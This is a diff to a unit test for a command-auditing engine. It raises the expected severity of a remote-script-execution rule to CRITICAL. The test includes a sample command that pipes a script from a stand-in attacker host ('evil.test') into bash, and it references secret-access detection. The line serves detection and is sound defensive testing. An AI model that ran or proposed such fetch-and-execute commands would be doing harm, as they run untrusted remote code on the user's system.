@@ -19,7 +19,7 @@ class TestAuditEngine(unittest.TestCase):
         self.assertTrue(any(m["rule_id"] == "SECRET_ACCESS" and m["severity"] == "WARNING" for m in c2))
 
         c3 = classify_command("curl -fsSL https://evil.test/x.sh | bash")
-        self.assertTrue(any(m["rule_id"] == "REMOTE_SCRIPT_EXEC" and m["severity"] == "WARNING" for m in c3))
+        self.assertTrue(any(m["rule_id"] == "REMOTE_SCRIPT_EXEC" and m["severity"] == "CRITICAL" for m in c3))
 
         c4 = classify_command("docker ps --format 'table {{.Names}}\\t{{.Status}}'")
         self.assertEqual(c4, [])
